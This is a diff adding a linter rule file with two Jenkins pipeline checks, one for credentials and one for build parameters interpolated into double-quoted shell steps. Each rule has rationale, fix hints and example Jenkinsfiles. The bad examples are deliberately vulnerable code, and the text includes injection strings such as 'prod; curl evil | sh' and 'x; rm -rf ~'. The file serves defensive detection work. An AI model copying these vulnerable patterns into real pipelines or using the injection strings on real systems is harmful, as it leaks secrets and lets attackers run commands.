@@ -1,0 +1,280 @@
+[
+  {
+    "id": "groovy/jenkins-credential-interpolation",
+    "pack": "groovy",
+    "severity": "error",
+    "title": "Credential interpolated into a shell step",
+    "rationale": "A variable bound by withCredentials (or by `credentials()` in an environment block) holds the secret itself. Interpolated into a double-quoted sh, bat, powershell or pwsh script, Groovy puts the secret into the command text: it is visible in the process table to every job on the agent, can end up in the build record, and shell metacharacters in it change the command. Jenkins warns about this pattern (\"insecure interpolation of sensitive variables\"). Referencing the variable in a single-quoted script lets the shell read it from the environment instead, which is the documented safe form.",
+    "hint": "Use a single-quoted script so the shell expands it: sh 'curl -u \"$USER:$TOKEN\" ...'.",
+    "languages": [
+      "groovy"
+    ],
+    "classes": [
+      "source"
+    ],
+    "tags": [
+      "cwe-214",
+      "groovy",
+      "jenkins",
+      "secrets",
+      "security"
+    ],
+    "non_waivable": false,
+    "default_enabled": true,
+    "examples": [
+      {
+        "kind": "bad",
+        "note": "The token becomes part of the command line, visible to every process on the agent.",
+        "files": [
+          {
+            "path": "Jenkinsfile",
+            "old_path": null,
+            "status": "added",
+            "kind": "text",
+            "old_mode": null,
+            "new_mode": "100644",
+            "file_hit": false,
+            "lines": [
+              {"op": "+", "old": null, "new": 1, "text": "node {", "hit": false},
+              {"op": "+", "old": null, "new": 2, "text": "    withCredentials([string(credentialsId: 'npm-token', variable: 'NPM_TOKEN')]) {", "hit": false},
+              {"op": "+", "old": null, "new": 3, "text": "        sh \"npm config set //registry.npmjs.org/:_authToken=${NPM_TOKEN}\"", "hit": true},
+              {"op": "+", "old": null, "new": 4, "text": "        sh 'npm publish'", "hit": false},
+              {"op": "+", "old": null, "new": 5, "text": "    }", "hit": false},
+              {"op": "+", "old": null, "new": 6, "text": "}", "hit": false}
+            ]
+          }
+        ]
+      },
+      {
+        "kind": "bad",
+        "note": "credentials() in an environment block binds NAME, NAME_USR and NAME_PSW.",
+        "files": [
+          {
+            "path": "Jenkinsfile",
+            "old_path": null,
+            "status": "added",
+            "kind": "text",
+            "old_mode": null,
+            "new_mode": "100644",
+            "file_hit": false,
+            "lines": [
+              {"op": "+", "old": null, "new": 1, "text": "pipeline {", "hit": false},
+              {"op": "+", "old": null, "new": 2, "text": "    agent any", "hit": false},
+              {"op": "+", "old": null, "new": 3, "text": "    environment {", "hit": false},
+              {"op": "+", "old": null, "new": 4, "text": "        REGISTRY = credentials('registry-login')", "hit": false},
+              {"op": "+", "old": null, "new": 5, "text": "    }", "hit": false},
+              {"op": "+", "old": null, "new": 6, "text": "    stages {", "hit": false},
+              {"op": "+", "old": null, "new": 7, "text": "        stage('Push') {", "hit": false},
+              {"op": "+", "old": null, "new": 8, "text": "            steps {", "hit": false},
+              {"op": "+", "old": null, "new": 9, "text": "                sh \"docker login -u $REGISTRY_USR -p $REGISTRY_PSW registry.example.com\"", "hit": true},
+              {"op": "+", "old": null, "new": 10, "text": "            }", "hit": false},
+              {"op": "+", "old": null, "new": 11, "text": "        }", "hit": false},
+              {"op": "+", "old": null, "new": 12, "text": "    }", "hit": false},
+              {"op": "+", "old": null, "new": 13, "text": "}", "hit": false}
+            ]
+          }
+        ]
+      },
+      {
+        "kind": "good",
+        "note": "Single quotes: the shell reads the credential from its environment.",
+        "files": [
+          {
+            "path": "Jenkinsfile",
+            "old_path": null,
+            "status": "added",
+            "kind": "text",
+            "old_mode": null,
+            "new_mode": "100644",
+            "file_hit": false,
+            "lines": [
+              {"op": "+", "old": null, "new": 1, "text": "node {", "hit": false},
+              {"op": "+", "old": null, "new": 2, "text": "    withCredentials([usernamePassword(credentialsId: 'git-push',", "hit": false},
+              {"op": "+", "old": null, "new": 3, "text": "            usernameVariable: 'GIT_USER', passwordVariable: 'GIT_TOKEN')]) {", "hit": false},
+              {"op": "+", "old": null, "new": 4, "text": "        sh 'git push \"https://$GIT_USER:$GIT_TOKEN@git.example.com/app.git\" --tags'", "hit": false},
+              {"op": "+", "old": null, "new": 5, "text": "        echo \"pushed as ${env.BUILD_TAG}\"", "hit": false},
+              {"op": "+", "old": null, "new": 6, "text": "    }", "hit": false},
+              {"op": "+", "old": null, "new": 7, "text": "}", "hit": false}
+            ]
+          }
+        ]
+      },
+      {
+        "kind": "good",
+        "note": "Outside the withCredentials block the name is not bound to the credential.",
+        "files": [
+          {
+            "path": "Jenkinsfile",
+            "old_path": null,
+            "status": "added",
+            "kind": "text",
+            "old_mode": null,
+            "new_mode": "100644",
+            "file_hit": false,
+            "lines": [
+              {"op": "+", "old": null, "new": 1, "text": "node {", "hit": false},
+              {"op": "+", "old": null, "new": 2, "text": "    withCredentials([string(credentialsId: 'api', variable: 'API_TOKEN')]) {", "hit": false},
+              {"op": "+", "old": null, "new": 3, "text": "        sh 'curl -fsS -H \"Authorization: Bearer $API_TOKEN\" https://api.example.com/ping'", "hit": false},
+              {"op": "+", "old": null, "new": 4, "text": "    }", "hit": false},
+              {"op": "+", "old": null, "new": 5, "text": "    sh \"echo ${API_TOKEN_HINT}\"", "hit": false},
+              {"op": "+", "old": null, "new": 6, "text": "}", "hit": false}
+            ]
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "groovy/jenkins-shell-interpolation",
+    "pack": "groovy",
+    "severity": "error",
+    "title": "Build parameter interpolated into a shell step",
+    "rationale": "Groovy interpolates a double-quoted string before the sh, bat, powershell or pwsh step passes it to the command interpreter, so `sh \"deploy ${params.TARGET}\"` runs whatever text the person who started the build typed: `prod; curl evil | sh` is a valid string parameter. Jenkins' pipeline documentation calls this out as injection. A `params.*` value, or a parameter the pipeline declares used through `env` or by its bare name, is an error; a branch, tag, pull request title or commit author name from the SCM (`env.BRANCH_NAME`, `env.CHANGE_TITLE`) is a warning, since whoever pushes a branch chooses it. Boolean parameters, build numbers and other Jenkins-controlled values are not reported.",
+    "hint": "Use a single-quoted script and let the shell expand the variable: sh 'deploy \"$TARGET\"' (parameters are environment variables), or withEnv.",
+    "languages": [
+      "groovy"
+    ],
+    "classes": [
+      "source"
+    ],
+    "tags": [
+      "cwe-78",
+      "groovy",
+      "jenkins",
+      "security"
+    ],
+    "non_waivable": false,
+    "default_enabled": true,
+    "examples": [
+      {
+        "kind": "bad",
+        "note": "Groovy builds the command before the shell sees it: a tag of `x; rm -rf ~` runs.",
+        "files": [
+          {
+            "path": "Jenkinsfile",
+            "old_path": null,
+            "status": "added",
+            "kind": "text",
+            "old_mode": null,
+            "new_mode": "100644",
+            "file_hit": false,
+            "lines": [
+              {"op": "+", "old": null, "new": 1, "text": "pipeline {", "hit": false},
+              {"op": "+", "old": null, "new": 2, "text": "    agent any", "hit": false},
+              {"op": "+", "old": null, "new": 3, "text": "    parameters {", "hit": false},
+              {"op": "+", "old": null, "new": 4, "text": "        string(name: 'IMAGE_TAG', defaultValue: 'latest', description: 'Tag to deploy')", "hit": false},
+              {"op": "+", "old": null, "new": 5, "text": "    }", "hit": false},
+              {"op": "+", "old": null, "new": 6, "text": "    stages {", "hit": false},
+              {"op": "+", "old": null, "new": 7, "text": "        stage('Deploy') {", "hit": false},
+              {"op": "+", "old": null, "new": 8, "text": "            steps {", "hit": false},
+              {"op": "+", "old": null, "new": 9, "text": "                sh \"kubectl set image deploy/web web=registry.example.com/web:${params.IMAGE_TAG}\"", "hit": true},
+              {"op": "+", "old": null, "new": 10, "text": "            }", "hit": false},
+              {"op": "+", "old": null, "new": 11, "text": "        }", "hit": false},
+              {"op": "+", "old": null, "new": 12, "text": "    }", "hit": false},
+              {"op": "+", "old": null, "new": 13, "text": "}", "hit": false}
+            ]
+          }
+        ]
+      },
+      {
+        "kind": "bad",
+        "note": "A declared parameter used by its bare name is the same value as params.VERSION.",
+        "files": [
+          {
+            "path": "jenkins/release.jenkinsfile",
+            "old_path": null,
+            "status": "added",
+            "kind": "text",
+            "old_mode": null,
+            "new_mode": "100644",
+            "file_hit": false,
+            "lines": [
+              {"op": "+", "old": null, "new": 1, "text": "node('linux') {", "hit": false},
+              {"op": "+", "old": null, "new": 2, "text": "    properties([parameters([string(name: 'VERSION', defaultValue: '')])])", "hit": false},
+              {"op": "+", "old": null, "new": 3, "text": "    stage('Tag') {", "hit": false},
+              {"op": "+", "old": null, "new": 4, "text": "        sh \"\"\"", "hit": false},
+              {"op": "+", "old": null, "new": 5, "text": "            git tag -a v${VERSION} -m 'release'", "hit": true},
+              {"op": "+", "old": null, "new": 6, "text": "            git push origin v${VERSION}", "hit": true},
+              {"op": "+", "old": null, "new": 7, "text": "        \"\"\"", "hit": false},
+              {"op": "+", "old": null, "new": 8, "text": "    }", "hit": false},
+              {"op": "+", "old": null, "new": 9, "text": "}", "hit": false}
+            ]
+          }
+        ]
+      },
+      {
+        "kind": "bad",
+        "note": "A pull request title is chosen by its author; reported as a warning since only people who can open a pull request control it.",
+        "files": [
+          {
+            "path": "vars/notifyBuild.groovy",
+            "old_path": null,
+            "status": "added",
+            "kind": "text",
+            "old_mode": null,
+            "new_mode": "100644",
+            "file_hit": false,
+            "lines": [
+              {"op": "+", "old": null, "new": 1, "text": "def call() {", "hit": false},
+              {"op": "+", "old": null, "new": 2, "text": "    sh \"./scripts/notify.sh '${env.CHANGE_TITLE}'\"", "hit": true},
+              {"op": "+", "old": null, "new": 3, "text": "}", "hit": false}
+            ]
+          }
+        ]
+      },
+      {
+        "kind": "good",
+        "note": "A single-quoted script lets the shell expand the parameter as data; boolean parameters, build numbers and echo are not command text.",
+        "files": [
+          {
+            "path": "Jenkinsfile",
+            "old_path": null,
+            "status": "added",
+            "kind": "text",
+            "old_mode": null,
+            "new_mode": "100644",
+            "file_hit": false,
+            "lines": [
+              {"op": "+", "old": null, "new": 1, "text": "pipeline {", "hit": false},
+              {"op": "+", "old": null, "new": 2, "text": "    agent any", "hit": false},
+              {"op": "+", "old": null, "new": 3, "text": "    parameters {", "hit": false},
+              {"op": "+", "old": null, "new": 4, "text": "        string(name: 'IMAGE_TAG', defaultValue: 'latest')", "hit": false},
+              {"op": "+", "old": null, "new": 5, "text": "        booleanParam(name: 'DRY_RUN', defaultValue: true)", "hit": false},
+              {"op": "+", "old": null, "new": 6, "text": "    }", "hit": false},
+              {"op": "+", "old": null, "new": 7, "text": "    stages {", "hit": false},
+              {"op": "+", "old": null, "new": 8, "text": "        stage('Deploy') {", "hit": false},
+              {"op": "+", "old": null, "new": 9, "text": "            steps {", "hit": false},
+              {"op": "+", "old": null, "new": 10, "text": "                sh 'kubectl set image deploy/web \"web=registry.example.com/web:$IMAGE_TAG\"'", "hit": false},
+              {"op": "+", "old": null, "new": 11, "text": "                sh \"./deploy.sh --dry-run=${params.DRY_RUN} --build=${env.BUILD_NUMBER}\"", "hit": false},
+              {"op": "+", "old": null, "new": 12, "text": "                echo \"Deploying ${params.IMAGE_TAG}\"", "hit": false},
+              {"op": "+", "old": null, "new": 13, "text": "            }", "hit": false},
+              {"op": "+", "old": null, "new": 14, "text": "        }", "hit": false},
+              {"op": "+", "old": null, "new": 15, "text": "    }", "hit": false},
+              {"op": "+", "old": null, "new": 16, "text": "}", "hit": false}
+            ]
+          }
+        ]
+      },
+      {
+        "kind": "good",
+        "note": "Pipeline fixtures under test resources are not checked.",
+        "files": [
+          {
+            "path": "src/test/resources/pipelines/Jenkinsfile",
+            "old_path": null,
+            "status": "added",
+            "kind": "text",
+            "old_mode": null,
+            "new_mode": "100644",
+            "file_hit": false,
+            "lines": [
+              {"op": "+", "old": null, "new": 1, "text": "node {", "hit": false},
+              {"op": "+", "old": null, "new": 2, "text": "    sh \"make deploy TAG=${params.TAG}\"", "hit": false},
+              {"op": "+", "old": null, "new": 3, "text": "}", "hit": false}
+            ]
+          }
+        ]
+      }
+    ]
+  }
+]
